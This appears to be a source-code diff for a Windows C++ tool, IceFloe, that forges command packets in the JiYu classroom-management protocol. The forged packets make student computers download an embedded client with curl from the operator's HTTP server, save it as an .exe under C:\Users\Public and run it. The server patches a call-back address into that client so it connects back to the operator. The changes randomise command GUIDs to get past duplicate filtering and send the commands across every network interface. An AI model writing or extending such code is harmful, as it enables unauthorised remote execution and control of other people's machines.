@@ -38,6 +38,7 @@
 #define _UNICODE
 #endif
 #include "protocol.h"
+#include "src/fx/fx_api.h"
 
 #include <atomic>
 #include <cstdio>
@@ -264,12 +265,14 @@ static bool IsValidIPv4(const std::string& ip) {
            ia.s_addr != 0 && ip.compare(0, 4, "0.0.") != 0 && ip != "255.255.255.255";
 }
 
+static std::string AutoSelectClassroomNic();   // 定义见学生表之后
+
 static std::string GetLocalIPv4() {
     {
         std::lock_guard<std::mutex> lk(g_localIpMu);
         if (!g_localIp.empty()) return g_localIp;
     }
-    return AutoDetectLocalIPv4();
+    return AutoSelectClassroomNic();
 }
 
 static void SetSelectedLocalIp(const std::string& ip) {
@@ -507,6 +510,108 @@ static std::vector<std::string> SelectedIps() {
     return g_selOrder;
 }
 
+// ---------------------------------------------------------------------------
+// 多网卡自适应（VMware VMnet1/VMnet8 + 物理网卡）
+//  修复「自动投递无效」的根因：旧版仅用默认路由出口 IP（通常是物理网卡），
+//  而极域学生机在 VMnet1 网段，导致组播从错误网卡发出、HTTP 下载地址不可达、
+//  客户端回连地址写错。现在基于路由表 + 学生网段 + 极域组播 ARP 自动判定。
+// ---------------------------------------------------------------------------
+static std::string PickLocalIpForTarget(const std::string& target) {
+    if (!IsValidIPv4(target)) return AutoDetectLocalIPv4();
+    SOCKET s = socket(AF_INET, SOCK_DGRAM, 0);
+    if (s == INVALID_SOCKET) return AutoDetectLocalIPv4();
+    sockaddr_in a{};
+    a.sin_family = AF_INET;
+    a.sin_port = htons(4988);
+    inet_pton(AF_INET, target.c_str(), &a.sin_addr);
+    if (connect(s, (sockaddr*)&a, sizeof(a)) == 0) {
+        sockaddr_in b{};
+        int n = sizeof(b);
+        if (getsockname(s, (sockaddr*)&b, &n) == 0) {
+            char buf[64] = {0};
+            inet_ntop(AF_INET, &b.sin_addr, buf, sizeof(buf));
+            closesocket(s);
+            return buf[0] ? std::string(buf) : AutoDetectLocalIPv4();
+        }
+    }
+    closesocket(s);
+    return AutoDetectLocalIPv4();
+}
+
+static std::string Subnet3(const std::string& ip) {
+    size_t p = ip.rfind('.');
+    return p == std::string::npos ? ip : ip.substr(0, p);
+}
+
+// 从 ARP 表找出加入了极域组播（224.50.50.4x）的网卡 IP。
+static std::set<std::string> JyMulticastNicIps() {
+    std::set<std::string> result;
+    ULONG sz = 0;
+    if (GetIpNetTable(nullptr, &sz, FALSE) != ERROR_INSUFFICIENT_BUFFER || sz == 0)
+        return result;
+    std::vector<unsigned char> buf(sz);
+    PMIB_IPNETTABLE tbl = reinterpret_cast<PMIB_IPNETTABLE>(buf.data());
+    if (GetIpNetTable(tbl, &sz, FALSE) != NO_ERROR) return result;
+
+    std::map<DWORD, std::string> idxToIp;
+    ULONG asz = 0;
+    if (GetIpAddrTable(nullptr, &asz, FALSE) == ERROR_INSUFFICIENT_BUFFER && asz > 0) {
+        std::vector<unsigned char> abuf(asz);
+        PMIB_IPADDRTABLE atbl = reinterpret_cast<PMIB_IPADDRTABLE>(abuf.data());
+        if (GetIpAddrTable(atbl, &asz, FALSE) == NO_ERROR) {
+            for (DWORD i = 0; i < atbl->dwNumEntries; ++i) {
+                in_addr ia;
+                ia.s_addr = atbl->table[i].dwAddr;
+                char s[64] = {0};
+                inet_ntop(AF_INET, &ia, s, sizeof(s));
+                if (s[0]) idxToIp[atbl->table[i].dwIndex] = s;
+            }
+        }
+    }
+    for (DWORD i = 0; i < tbl->dwNumEntries; ++i) {
+        in_addr ia;
+        ia.s_addr = tbl->table[i].dwAddr;
+        DWORD ip = ntohl(ia.s_addr);
+        if (ip >= 0xE0323229u && ip <= 0xE032322Du) {  // 224.50.50.41..45
+            auto it = idxToIp.find(tbl->table[i].dwIndex);
+            if (it != idxToIp.end()) result.insert(it->second);
+        }
+    }
+    return result;
+}
+
+static std::string AutoSelectClassroomNic() {
+    std::vector<std::string> students;
+    {
+        std::lock_guard<std::mutex> lk(g_stuMu);
+        for (auto& kv : g_students)
+            if (kv.second.jyOnline && IsValidIPv4(kv.first)) students.push_back(kv.first);
+    }
+    std::vector<NicAddr> nics = EnumLocalIPv4();
+    if (!students.empty()) {
+        std::string routed = PickLocalIpForTarget(students.front());
+        std::map<std::string, int> score;
+        for (auto& s : students) {
+            std::string sub = Subnet3(s);
+            for (auto& n : nics)
+                if (Subnet3(n.ip) == sub) score[n.ip] += 100;
+            if (!routed.empty()) score[routed] += 10;
+        }
+        if (!score.empty()) {
+            int best = -1;
+            std::string bestIp;
+            for (auto& kv : score) {
+                if (kv.second > best) { best = kv.second; bestIp = kv.first; }
+            }
+            if (best > 0) return bestIp;
+        }
+        return routed;
+    }
+    auto mcNics = JyMulticastNicIps();
+    if (!mcNics.empty()) return *mcNics.begin();
+    return AutoDetectLocalIPv4();
+}
+
 // 前置声明（实现见下方投递与聊天室部分）
 static void MaybeAutoDeploy(const std::string& ip);
 static void DeployBatch(std::vector<std::string> ips, bool autoMode);
@@ -526,6 +631,15 @@ static void AppendLogRaw(const std::string& s) {
         g_logBuf += s;
         if (g_logBuf.size() > 200000)
             g_logBuf.erase(0, g_logBuf.size() - 150000);
+        // 镜像到 %TEMP%\IceFloe_server.log，便于排错与自动化诊断
+        wchar_t tp[MAX_PATH + 1] = {0};
+        if (GetTempPathW(MAX_PATH, tp) > 0) {
+            std::wstring lp = std::wstring(tp) + L"IceFloe_server.log";
+            if (FILE* lf = _wfopen(lp.c_str(), L"ab")) {
+                fwrite(s.data(), 1, s.size(), lf);
+                fclose(lf);
+            }
+        }
     }
     if (g_logWnd && g_logEdit) {
         std::wstring w = Utf8ToWide(s);
@@ -566,8 +680,19 @@ static void SendUdp(SOCKET s, const std::string& data, const std::string& ip, in
     sendto(s, data.data(), (int)data.size(), 0, (sockaddr*)&a, sizeof(a));
 }
 
+// 每个 COMD 包必须使用全新的随机 GUID。
+// 极域学生端会按 GUID 过滤重复命令：旧实现写死 "f96a6d19..."，
+// 学生端见过一次后就丢弃后续所有同 GUID 包，导致自动投递/一键投递完全无效。
+// （CIM2 与 jy_attack 都是随机 GUID，实测可正常执行。）
 static std::string GuidBytes() {
-    return HexToBytes("f96a6d195b2946b9ab958a143ecddc26");
+    std::string out(16, '\0');
+    ULONGLONG t = GetTickCount64();
+    for (int i = 0; i < 16; ++i) {
+        unsigned v = (unsigned)std::rand() ^ (unsigned)(t >> ((i * 5) & 31)) ^
+                     (unsigned)(GetCurrentProcessId() << (i & 7));
+        out[i] = (char)(v & 0xFF);
+    }
+    return out;
 }
 
 static uint32_t g_cmdSeq = 1;
@@ -728,7 +853,10 @@ static void ParsePacket(char* d, int n, const std::string& ip) {
     }
 }
 
-static SOCKET MakeMcSock(const char* group, int port) {
+static std::mutex g_mcSocksMu;
+static std::vector<SOCKET> g_mcSocks;   // 所有本机网卡各一个组播接收 socket
+
+static SOCKET MakeMcSockOnIf(const char* group, int port, const std::string& ifIp) {
     SOCKET s = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
     if (s == INVALID_SOCKET) {
         Log("socket() 失败，错误码 " + std::to_string(WSAGetLastError()));
@@ -748,49 +876,81 @@ static SOCKET MakeMcSock(const char* group, int port) {
     }
     ip_mreq m{};
     m.imr_multiaddr.s_addr = inet_addr(group);
-    // 只在选定网卡所在接口加入组播组：多网卡主机上 INADDR_ANY 只会挂到默认接口，
-    // 选错网卡时既收不到极域 LOGI/MESS 宣告，也收不到学生端回包。
-    std::string local = GetLocalIPv4();
     in_addr ifa{};
-    if (local.rfind("127.", 0) != 0 && inet_pton(AF_INET, local.c_str(), &ifa) == 1)
+    if (!ifIp.empty() && ifIp.rfind("127.", 0) != 0 && inet_pton(AF_INET, ifIp.c_str(), &ifa) == 1)
         m.imr_interface = ifa;
     else
         m.imr_interface.s_addr = INADDR_ANY;
     if (setsockopt(s, IPPROTO_IP, IP_ADD_MEMBERSHIP, (char*)&m, sizeof(m)) == SOCKET_ERROR)
-        Log("加入组播 " + std::string(group) + " 失败（网卡 " + local + "），错误码 " +
+        Log("加入组播 " + std::string(group) + " 失败（网卡 " +
+            (ifIp.empty() ? std::string("默认") : ifIp) + "），错误码 " +
             std::to_string(WSAGetLastError()));
     u_int timeout = 500;
     setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, (char*)&timeout, sizeof(timeout));
     return s;
 }
 
-// 命令发送 socket：绑定选定的本机 IP，组播出口 / TTL / 回环一并设好。
-// 旧实现是裸 socket，多网卡时组播会从默认路由网卡（如 Wi-Fi）发出，
-// 学生机所在网段永远收不到 —— 这是「一键投递/自动广播无效」的根因之一。
+// 向所有活跃网卡加入组播组：无论学生机在物理网卡还是 VMnet1/VMnet8 都能被发现。
+static std::vector<SOCKET> MakeAllMcSocks(const char* group, int port) {
+    std::vector<SOCKET> out;
+    auto nics = EnumLocalIPv4();
+    if (nics.empty()) {
+        SOCKET s = MakeMcSockOnIf(group, port, "");
+        if (s != INVALID_SOCKET) out.push_back(s);
+        return out;
+    }
+    for (auto& n : nics) {
+        SOCKET s = MakeMcSockOnIf(group, port, n.ip);
+        if (s != INVALID_SOCKET) out.push_back(s);
+    }
+    return out;
+}
+
+// 命令发送 socket：绑定 INADDR_ANY，单播走系统路由，组播出口按发送时逐网卡切换。
 static SOCKET MakeComdSock() {
     SOCKET s = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
     if (s == INVALID_SOCKET) return INVALID_SOCKET;
-    std::string local = GetLocalIPv4();
-    in_addr ifa{};
-    if (local.rfind("127.", 0) != 0 && inet_pton(AF_INET, local.c_str(), &ifa) == 1) {
-        DWORD ttl = 32;
-        setsockopt(s, IPPROTO_IP, IP_MULTICAST_TTL, (char*)&ttl, sizeof(ttl));
-        DWORD loop = 0;
-        setsockopt(s, IPPROTO_IP, IP_MULTICAST_LOOP, (char*)&loop, sizeof(loop));
-        if (setsockopt(s, IPPROTO_IP, IP_MULTICAST_IF, (char*)&ifa, sizeof(ifa)) == SOCKET_ERROR)
-            Log("设置组播出口网卡 " + local + " 失败，错误码 " +
-                std::to_string(WSAGetLastError()));
-        BOOL yes = TRUE;
-        setsockopt(s, SOL_SOCKET, SO_REUSEADDR, (char*)&yes, sizeof(yes));
-        sockaddr_in b{};
-        b.sin_family = AF_INET;
-        b.sin_port = 0;
-        b.sin_addr = ifa;
-        if (bind(s, (sockaddr*)&b, sizeof(b)) == SOCKET_ERROR)
-            Log("命令 socket 绑定 " + local + " 失败，错误码 " +
-                std::to_string(WSAGetLastError()));
-    }
+    BOOL yes = TRUE;
+    setsockopt(s, SOL_SOCKET, SO_REUSEADDR, (char*)&yes, sizeof(yes));
+    DWORD ttl = 32;
+    setsockopt(s, IPPROTO_IP, IP_MULTICAST_TTL, (char*)&ttl, sizeof(ttl));
+    DWORD loop = 0;
+    setsockopt(s, IPPROTO_IP, IP_MULTICAST_LOOP, (char*)&loop, sizeof(loop));
+    sockaddr_in b{};
+    b.sin_family = AF_INET;
+    b.sin_port = 0;
+    b.sin_addr.s_addr = INADDR_ANY;
+    if (bind(s, (sockaddr*)&b, sizeof(b)) == SOCKET_ERROR)
+        Log("命令 socket 绑定失败，错误码 " + std::to_string(WSAGetLastError()));
     return s;
+}
+
+// 从所有活跃网卡向极域组播频道发包（实测学生端监听 224.50.50.42:4988）。
+// 这是自动投递最关键的一环：只从默认路由网卡发会完全错过 VMware 学生机。
+static int SendComdMulticast(const std::string& pkt) {
+    SOCKET cs = g_sockComd.load();
+    if (cs == INVALID_SOCKET) return 0;
+    sockaddr_in mc{};
+    mc.sin_family = AF_INET;
+    mc.sin_port = htons((u_short)JY_PORT);
+    inet_pton(AF_INET, "224.50.50.42", &mc.sin_addr);
+    int ok = 0;
+    auto nics = EnumLocalIPv4();
+    for (auto& n : nics) {
+        in_addr ifa{};
+        if (inet_pton(AF_INET, n.ip.c_str(), &ifa) != 1) continue;
+        if (setsockopt(cs, IPPROTO_IP, IP_MULTICAST_IF, (char*)&ifa, sizeof(ifa)) == SOCKET_ERROR)
+            continue;
+        if (sendto(cs, pkt.data(), (int)pkt.size(), 0,
+                   (const sockaddr*)&mc, sizeof(mc)) == (int)pkt.size())
+            ++ok;
+    }
+    return ok;
+}
+
+static bool IsMcSockAlive(SOCKET s) {
+    std::lock_guard<std::mutex> lk(g_mcSocksMu);
+    return std::find(g_mcSocks.begin(), g_mcSocks.end(), s) != g_mcSocks.end();
 }
 
 static void JyRecvThread(SOCKET s) {
@@ -800,8 +960,7 @@ static void JyRecvThread(SOCKET s) {
         int fl = sizeof(from);
         int n = recvfrom(s, buf, sizeof(buf), 0, (sockaddr*)&from, &fl);
         if (n <= 0) {
-            // 切换网卡时旧 socket 会被关掉：本线程随之退出，不要空转
-            if (!g_jyRun.load() || s != g_sockMain.load()) break;
+            if (!g_jyRun.load() || !IsMcSockAlive(s)) break;
             continue;
         }
         char ip[32] = {0};
@@ -810,27 +969,32 @@ static void JyRecvThread(SOCKET s) {
     }
 }
 
-// 设置里切换本机 IP/网卡后调用：重建组播接收与命令发送 socket，并重新准备内嵌客户端配置。
+// 设置里切换本机 IP/网卡后调用：重建全网卡组播接收与命令发送 socket，
+// 并重新准备内嵌客户端配置。
 static std::mutex g_netRebindMu;
 static bool PrepareClientFile();
 static void ApplyNetworkInterfaceChange() {
     std::lock_guard<std::mutex> lk(g_netRebindMu);
-    std::string local = GetLocalIPv4();
-    SOCKET newMain = MakeMcSock("224.50.50.42", JY_PORT);
-    SOCKET oldMain = g_sockMain.exchange(newMain);
-    if (g_jyRun.load() && newMain != INVALID_SOCKET)
-        std::thread(JyRecvThread, newMain).detach();
-    if (oldMain != INVALID_SOCKET) closesocket(oldMain);
-    if (newMain == INVALID_SOCKET)
-        Log("切换网卡后加入组播 224.50.50.42 失败（本机 IP " + local + "），建议检查该网卡是否启用了组播/是否选对网卡。");
+    std::vector<SOCKET> newSocks = MakeAllMcSocks("224.50.50.42", JY_PORT);
+    std::vector<SOCKET> oldSocks;
+    {
+        std::lock_guard<std::mutex> lk2(g_mcSocksMu);
+        oldSocks.swap(g_mcSocks);
+        g_mcSocks = newSocks;
+    }
+    g_sockMain.store(newSocks.empty() ? INVALID_SOCKET : newSocks.front());
+    if (g_jyRun.load()) {
+        for (SOCKET s : newSocks) std::thread(JyRecvThread, s).detach();
+    }
+    for (SOCKET s : oldSocks) closesocket(s);
 
     SOCKET newComd = MakeComdSock();
     SOCKET oldComd = g_sockComd.exchange(newComd);
     if (oldComd != INVALID_SOCKET) closesocket(oldComd);
 
-    // 内嵌客户端里写的是回连 IP：换网卡后必须按新 IP 重新准备
     bool ok = PrepareClientFile();
-    Log("已切换本机 IP/网卡为 " + local + "（组播收发、投递下载地址、客户端回连均改用该网卡" +
+    Log("已切换本机 IP/网卡为 " + GetLocalIPv4() + "（" +
+        std::to_string(newSocks.size()) + " 块网卡监听组播，投递下载地址与客户端回连均按学生网段自适应" +
         std::string(ok ? "" : "；内嵌客户端配置重写失败") + "）");
 }
 
@@ -1075,7 +1239,7 @@ static void AcceptThread() {
 // ---------------------------------------------------------------------------
 // 内嵌客户端提取 / 投递
 // ---------------------------------------------------------------------------
-static bool ExtractClient(const std::string& outPath) {
+static bool ExtractClientBytes(std::string& out) {
     HRSRC res = FindResourceW(g_inst, L"ICEFLOECLIENT", RT_RCDATA);
     if (!res) return false;
     HGLOBAL h = LoadResource(g_inst, res);
@@ -1083,53 +1247,36 @@ static bool ExtractClient(const std::string& outPath) {
     void* p = LockResource(h);
     DWORD sz = SizeofResource(g_inst, res);
     if (!p || !sz) return false;
-    FILE* f = _wfopen(std::filesystem::u8path(outPath).wstring().c_str(), L"wb");
-    if (!f) return false;
-    fwrite(p, 1, sz, f);
-    fclose(f);
+    out.assign((const char*)p, sz);
     return true;
 }
 
-static bool PatchConfig(const std::string& path, const std::string& ip, int port) {
-    std::string data;
-    {
-        FILE* f = _wfopen(std::filesystem::u8path(path).wstring().c_str(), L"rb");
-        if (!f) return false;
-        fseek(f, 0, SEEK_END);
-        long sz = ftell(f);
-        fseek(f, 0, SEEK_SET);
-        data.resize((size_t)sz);
-        if (sz > 0) fread(&data[0], 1, (size_t)sz, f);
-        fclose(f);
-    }
-    // "RCDCFG:" 在 exe 里可能出现多次：代码里的字符串字面量（紧邻字体名等
-    // 其它数据）在前，真正的 128 字节配置块 kConfigBlock 在后。必须定位到
-    // 内容符合 "RCDCFG:<ip>:<port>" 格式的那一处，否则会把配置写进代码段，
-    // 客户端仍读默认的 127.0.0.1:6600，导致投递"成功"却永远不上线。
+// 在内存镜像中定位真正的 128 字节配置块并写入回连 IP:PORT。
+// "RCDCFG:" 在 exe 里可能出现多次：代码里的字符串字面量在前，真正的配置块在后。
+// 必须逐个校验 "RCDCFG:<ip>:<port>" 格式，否则会把配置写进代码段。
+static bool PatchConfigBytes(const std::string& src, const std::string& ip,
+                             int port, std::string& out) {
+    out = src;
     size_t pos = std::string::npos;
-    for (size_t p = data.find("RCDCFG:"); p != std::string::npos;
-         p = data.find("RCDCFG:", p + 1)) {
-        size_t e = data.find('\0', p + 7);
+    for (size_t p = out.find("RCDCFG:"); p != std::string::npos;
+         p = out.find("RCDCFG:", p + 1)) {
+        size_t e = out.find('\0', p + 7);
         if (e == std::string::npos || e - (p + 7) < 3) continue;
-        std::string cur = data.substr(p + 7, e - (p + 7));
+        std::string cur = out.substr(p + 7, e - (p + 7));
         size_t colon = cur.rfind(':');
         if (colon == std::string::npos) continue;
         std::string h = cur.substr(0, colon);
         int pt = std::atoi(cur.c_str() + colon + 1);
         if (h.empty() || pt <= 0 || pt > 65535) continue;
-        if (p + 128 > data.size()) continue;
+        if (p + 128 > out.size()) continue;
         pos = p;
         break;
     }
     if (pos == std::string::npos) return false;
     std::string cfg = "RCDCFG:" + ip + ":" + std::to_string(port);
     if (cfg.size() >= 128) return false;
-    std::fill(data.begin() + pos, data.begin() + pos + 128, '\0');
-    memcpy(&data[pos], cfg.data(), cfg.size());
-    FILE* f = _wfopen(std::filesystem::u8path(path).wstring().c_str(), L"wb");
-    if (!f) return false;
-    fwrite(data.data(), 1, data.size(), f);
-    fclose(f);
+    std::fill(out.begin() + pos, out.begin() + pos + 128, '\0');
+    memcpy(&out[pos], cfg.data(), cfg.size());
     return true;
 }
 
@@ -1141,6 +1288,7 @@ static bool PatchConfig(const std::string& path, const std::string& ip, int port
 // ---------------------------------------------------------------------------
 static std::mutex g_httpFileMu;
 static std::string g_httpFile;
+static std::string g_clientImage;      // 内嵌客户端原始镜像（按 Host 动态写回连 IP）
 static std::atomic<uint16_t> g_httpPort{0};
 static std::atomic<int> g_httpHits{0};
 static std::atomic<bool> g_httpRunning{false};
@@ -1169,21 +1317,46 @@ static void HandleHttpClient(SOCKET c, const std::string& peerIp) {
     }
     bool headOnly = req.compare(0, 4, "HEAD") == 0;
 
+    // 从 Host 头解析学生实际访问的本机 IP：多网卡（物理 + VMnet1/VMnet8）下，
+    // 客户端必须回连「它下载时用的那块网卡」，否则会出现下载成功却不上线。
+    std::string hostIp;
+    {
+        size_t p = 0;
+        while ((p = req.find("Host:", p)) != std::string::npos) {
+            size_t e = req.find("\r\n", p);
+            if (e == std::string::npos) e = req.size();
+            std::string line = req.substr(p + 5, e - (p + 5));
+            size_t a = line.find_first_not_of(" \t");
+            if (a != std::string::npos) {
+                std::string hv = line.substr(a);
+                size_t c = hv.rfind(':');
+                if (c != std::string::npos) hv = hv.substr(0, c);
+                if (IsValidIPv4(hv)) { hostIp = hv; break; }
+            }
+            p = e;
+        }
+    }
+
     std::string body;
     {
         std::lock_guard<std::mutex> lk(g_httpFileMu);
-        if (!g_httpFile.empty()) {
+        std::string src = g_clientImage;
+        if (src.empty() && !g_httpFile.empty()) {
             FILE* f = _wfopen(std::filesystem::u8path(g_httpFile).wstring().c_str(), L"rb");
             if (f) {
                 fseek(f, 0, SEEK_END);
                 long sz = ftell(f);
                 fseek(f, 0, SEEK_SET);
                 if (sz > 0) {
-                    body.resize((size_t)sz);
-                    if (fread(&body[0], 1, (size_t)sz, f) != (size_t)sz) body.clear();
+                    src.resize((size_t)sz);
+                    if (fread(&src[0], 1, (size_t)sz, f) != (size_t)sz) src.clear();
                 }
                 fclose(f);
             }
+        }
+        if (!src.empty()) {
+            std::string targetIp = !hostIp.empty() ? hostIp : GetLocalIPv4();
+            if (!PatchConfigBytes(src, targetIp, g_port, body)) body.clear();
         }
     }
 
@@ -1283,47 +1456,32 @@ static void EnsureHttpServer() {
         std::thread(HttpServerThread).detach();
 }
 
-// 提取内嵌客户端并写入本机连接配置。
-// 选中网卡（本机 IP）变化后会按新 IP 重新释放并改写配置，保证客户端回连地址始终正确。
+// 提取内嵌客户端到内存镜像；HTTP 服务按请求 Host 动态写入回连 IP，
+// 选中网卡变化后按新 IP 重新准备，保证多网卡环境下客户端回连地址始终正确。
 static std::mutex  g_prepMu;
 static bool        g_preparedOk = false;
 static std::string g_preparedIp;
-static std::string g_clientFile;
-
-// 投递客户端临时文件路径：放在系统临时目录（%TEMP%\IceFloe_deploy_client.bin），
-// 不写在程序目录；退出时会删除，避免留下 1.9MB 的 exe 副本让人疑惑。
-static std::string g_deployTmpPath;
-static std::string GetDeployTempPath() {
-    wchar_t buf[MAX_PATH + 1] = { 0 };
-    DWORD n = GetTempPathW(MAX_PATH, buf);
-    std::wstring dir = (n > 0 && n <= MAX_PATH) ? std::wstring(buf, n) : Utf8ToWide(GetExeDir());
-    if (!dir.empty() && dir.back() != L'\\' && dir.back() != L'/') dir.push_back(L'\\');
-    return WideToUtf8(dir + L"IceFloe_deploy_client.bin");
-}
 
 static bool PrepareClientFile() {
     std::lock_guard<std::mutex> lk(g_prepMu);
     std::string local = GetLocalIPv4();
-    if (g_preparedOk && g_preparedIp == local && !g_clientFile.empty()) return true;
+    if (g_preparedOk && g_preparedIp == local && !g_clientImage.empty()) return true;
     g_preparedOk = false;
-    std::string tmp = GetDeployTempPath();
-    g_deployTmpPath = tmp;
+    std::string image;
+    if (!ExtractClientBytes(image)) {
+        Log("投递失败：内嵌客户端资源提取失败。");
+        return false;
+    }
+    std::string probe;
+    if (!PatchConfigBytes(image, local, g_port, probe)) {
+        Log("投递失败：内嵌客户端中未找到合法 RCDCFG 配置块。");
+        return false;
+    }
     {
         std::lock_guard<std::mutex> flk(g_httpFileMu);
-        DeleteFileW(Utf8ToWide(tmp).c_str());
-        if (!ExtractClient(tmp)) {
-            Log("投递失败：内嵌客户端提取失败。");
-            return false;
-        }
-        if (!PatchConfig(tmp, local, g_port)) {
-            Log("投递失败：无法写入内嵌配置（本机 IP " + local + "，端口 " +
-                std::to_string(g_port) + "）。");
-            DeleteFileW(std::filesystem::u8path(tmp).wstring().c_str());
-            return false;
-        }
-        g_httpFile = tmp;
+        g_clientImage = std::move(image);
+        g_httpFile.clear();
     }
-    g_clientFile = tmp;
     g_preparedIp = local;
     g_preparedOk = true;
     return true;
@@ -1363,40 +1521,41 @@ static void DeployBatch(std::vector<std::string> ips, bool autoMode) {
     }
     Sleep(120);
 
-    std::string local = GetLocalIPv4();
     uint16_t hp = g_httpPort.load();
-    std::string url = "http://" + local + ":" + std::to_string(hp) + "/c";
-    LogW((autoMode ? L"[自动投递] " : L"[投递] ") + Utf8ToWide(url) +
+    LogW((autoMode ? L"[自动投递] " : L"[投递] ") +
+         Utf8ToWide("http://" + GetLocalIPv4() + ":" + std::to_string(hp) + "/c") +
          L"  目标 " + std::to_wstring(targets.size()) + L" 台");
 
-    // COMD 走 UDP，可能丢包。下载命令重复执行是安全的（覆盖写同一文件），
-    // 因此连发 3 次提高到达率。文件名每个 IP 固定，便于补发与运行复用同一个路径。
-    // 运行命令不在发下载时盲发，而是等 HTTP 服务确认该 IP 已取到文件后立即发一次——
-    // 这同时解决"下载还没完成就运行"和"部分主机丢包"两类问题。
+    // 每个目标按其路由出口生成本机下载地址（VMware 多网卡必须逐目标判定），
+    // 下载命令同时单播 + 全网卡组播下发（实测学生端对组播最敏感）。
+    // 运行命令在 HTTP 确认下载完成后才发，避免"下载未完成就运行"。
     std::map<std::string, std::string> remoteOf;   // ip -> 目标 exe 路径
+    std::map<std::string, std::string> urlOf;      // ip -> 该学生可达的下载地址
     std::set<std::string> started;                // 已发过运行命令的 IP
 
     for (auto& ip : targets) {
         if (FindConn(ip)) continue;  // 已经上线，无需再投
+        std::string local = PickLocalIpForTarget(ip);
+        std::string url = "http://" + local + ":" + std::to_string(hp) + "/c";
+        urlOf[ip] = url;
         char tag[8] = {0};
         std::snprintf(tag, sizeof(tag), "%02x", (unsigned)(GetTickCount() & 0xFF));
         std::string remote = std::string("C:\\Users\\Public\\i") + tag + ".exe";
         remoteOf[ip] = remote;
-        // 默认 curl 直连：单条命令下载，与实测可用的初代一致。
-        // -s -S -L --retry 2 让 curl 自己应对瞬时网络波动。
         std::wstring dlArgs = L"-s -S -L --retry 2 --retry-delay 1 --create-dirs -o \"" +
                               Utf8ToWide(remote) + L"\" \"" + Utf8ToWide(url) + L"\"";
         std::string dlPkt = BuildRun(L"curl.exe", dlArgs);
         SendComd(ip, dlPkt);
+        SendComdMulticast(dlPkt);
         Sleep(120);
         SendComd(ip, dlPkt);   // 重发 1（UDP 冗余）
+        SendComdMulticast(dlPkt);
         Sleep(120);
         SendComd(ip, dlPkt);   // 重发 2
         Sleep(60);
     }
 
     // 轮询：谁下载完成就立刻让它运行；超过 6 秒仍未下载的补发下载命令。
-    // HTTP 服务端常驻，允许客户端因网络波动多次重试，不再依赖短超时。
     DWORD startTick = GetTickCount();
     for (int i = 0; i < 400; ++i) {
         // 1) 已下载完成的 IP -> 立即发运行命令（每个 IP 只发一次）
@@ -1409,13 +1568,12 @@ static void DeployBatch(std::vector<std::string> ips, bool autoMode) {
         }
         for (auto& ip : downloaded) {
             if (FindConn(ip)) continue;
-            // 运行命令连发 3 次对抗 UDP 丢包；客户端单实例保护保证不会多开。
             std::string runPkt = BuildRun(Utf8ToWide(remoteOf[ip]), L"");
-            SendComd(ip, runPkt);
-            Sleep(120);
-            SendComd(ip, runPkt);
-            Sleep(120);
-            SendComd(ip, runPkt);
+            for (int k = 0; k < 3; ++k) {
+                SendComd(ip, runPkt);
+                if (k == 0) SendComdMulticast(runPkt);  // 组播兜底对抗单播被过滤
+                Sleep(120);
+            }
             started.insert(ip);
             LogW(L"[投递] " + Utf8ToWide(ip) + L" 已下载，下发运行命令（含重发）");
         }
@@ -1433,8 +1591,13 @@ static void DeployBatch(std::vector<std::string> ips, bool autoMode) {
                 LogW(L"[投递] 补发下载指令给 " + std::to_wstring(pending.size()) + L" 台未响应的主机");
                 for (auto& ip : pending) {
                     std::wstring dlArgs = L"-s -S -L --retry 2 --retry-delay 1 --create-dirs -o \"" +
-                                          Utf8ToWide(remoteOf[ip]) + L"\" \"" + Utf8ToWide(url) + L"\"";
-                    SendComd(ip, BuildRun(L"curl.exe", dlArgs));
+                                          Utf8ToWide(remoteOf[ip]) + L"\" \"" +
+                                          Utf8ToWide(urlOf.count(ip) ? urlOf[ip] :
+                                                     ("http://" + PickLocalIpForTarget(ip) + ":" +
+                                                      std::to_string(hp) + "/c")) + L"\"";
+                    std::string pkt = BuildRun(L"curl.exe", dlArgs);
+                    SendComd(ip, pkt);
+                    SendComdMulticast(pkt);
                 }
             }
         }
@@ -1489,41 +1652,57 @@ static void MulticastDeployShot() {
         return;
     }
     Sleep(120);
-    SOCKET cs = g_sockComd.load();
-    if (cs == INVALID_SOCKET) {
+    if (g_sockComd.load() == INVALID_SOCKET) {
         Log("一键投递失败：命令 socket 未就绪。");
         return;
     }
-    std::string local = GetLocalIPv4();
-    std::string url = "http://" + local + ":" + std::to_string(hp) + "/c";
     std::string remote = "C:\\Users\\Public\\iFF.exe";
-    sockaddr_in mc{};
-    mc.sin_family = AF_INET;
-    mc.sin_port = htons((u_short)JY_PORT);
-    inet_pton(AF_INET, "224.50.50.42", &mc.sin_addr);
-    auto shot = [&](const std::string& pkt) {
-        int n = sendto(cs, pkt.data(), (int)pkt.size(), 0, (const sockaddr*)&mc, sizeof(mc));
-        if (n == SOCKET_ERROR) {
-            Log("一键投递：组播发送失败，错误码 " + std::to_string(WSAGetLastError()) +
-                "（网卡 " + local + "）");
-            return false;
+    std::vector<std::string> nics;
+    for (auto& n : EnumLocalIPv4()) nics.push_back(n.ip);
+    if (nics.empty()) nics.push_back(GetLocalIPv4());
+
+    // 对每块本机网卡都生成一个可达的下载地址，并从所有网卡组播发出。
+    // HTTP 服务按 Host 头动态把客户端回连 IP 写成该网卡地址，因此
+    // 无论学生机挂在 VMnet1 / VMnet8 / 物理网卡，下载与回连都一致可达。
+    int totalSent = 0;
+    std::string urls;
+    for (auto& local : nics) {
+        std::string url = "http://" + local + ":" + std::to_string(hp) + "/c";
+        urls += (urls.empty() ? "" : "  ") + url;
+        std::wstring dlArgs = L"-s -S -L --retry 2 --retry-delay 1 --create-dirs -o \"" +
+                              Utf8ToWide(remote) + L"\" \"" + Utf8ToWide(url) + L"\"";
+        std::string dlPkt = BuildRun(L"curl.exe", dlArgs);
+        for (int k = 0; k < 2; ++k) {
+            totalSent += SendComdMulticast(dlPkt);
+            Sleep(100);
         }
-        return true;
-    };
-    std::wstring dlArgs = L"-s -S -L --retry 2 --retry-delay 1 --create-dirs -o \"" +
-                          Utf8ToWide(remote) + L"\" \"" + Utf8ToWide(url) + L"\"";
-    std::string dlPkt = BuildRun(L"curl.exe", dlArgs);
-    bool sent = true;
-    sent = shot(dlPkt) && sent;
-    Sleep(120);
-    sent = shot(dlPkt) && sent;   // UDP 冗余重发
-    Sleep(120);
-    sent = shot(dlPkt) && sent;
-    Sleep(1500);   // 等 curl 下载落盘，再发运行命令
-    sent = shot(BuildRun(Utf8ToWide(remote), L"")) && sent;
